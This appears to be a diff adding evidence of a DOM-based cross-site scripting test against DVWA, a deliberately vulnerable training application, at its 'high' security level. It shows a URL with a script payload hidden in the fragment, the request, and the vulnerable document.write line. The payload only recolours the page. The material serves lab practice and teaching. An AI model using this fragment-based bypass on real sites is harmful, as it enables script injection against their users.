@@ -1,0 +1,20 @@
+Browser URL used
+```text
+http://[REDACTED_INTERNAL_IP]/dvwa/vulnerabilities/xss_d/?default=English#<script>document.body.style.background='red';document.body.dataset.xss='high'</script>
+```
+
+HTTP Request
+```http
+GET /dvwa/vulnerabilities/xss_d/?default=English HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+Cookie: [authenticated DVWA session; security=high]
+```
+
+HTTP Response
+```http
+HTTP/1.1 200 OK
+Content-Type: text/html;charset=utf-8
+...
+
+document.write("<option value='" + lang + "'>" + decodeURI(lang) + "</option>");
+```
